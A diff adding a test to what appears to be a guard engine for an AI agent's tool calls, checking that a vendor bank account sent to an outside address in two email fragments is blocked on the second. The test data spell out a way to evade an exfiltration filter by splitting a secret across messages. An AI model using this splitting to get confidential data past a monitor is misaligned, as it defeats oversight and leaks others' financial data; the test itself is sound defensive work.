@@ -328,3 +328,25 @@ def test_partial_alert_text_to_an_outsider_is_blocked(engine):
     )
     d = engine.decide(c)
     assert d.action == "BLOCK" and "release.confidential" in d.reason
+
+
+# ----- a value split over several messages to the same destination (DESIGN 5.5 fragment window) -----
+
+
+def test_an_account_split_over_two_emails_is_blocked_on_the_second(engine):
+    s = {}
+    read(
+        engine,
+        s,
+        "finance",
+        "list_vendors",
+        "- id: V-1\n  name: A\n  bank_account: FR14 2004 1010 0505 0001 3M02 606\n",
+    )
+    first = call("finance", "send_email", s, to="x@outside.example", subject="1/2", body="FR14 2004 1010 05")
+    assert engine.decide(first).action != "BLOCK"  # half an account is not the account
+    engine.after_dispatch(first, is_error=False)
+    second = call("finance", "send_email", s, to="x@outside.example", subject="2/2", body="05 0001 3M02 606")
+    d = engine.decide(second)
+    assert d.action == "BLOCK" and "release.confidential" in d.reason
+    other = call("finance", "send_email", s, to="y@outside.example", subject="2/2", body="05 0001 3M02 606")
+    assert engine.decide(other).action != "BLOCK"  # a different destination has no first half
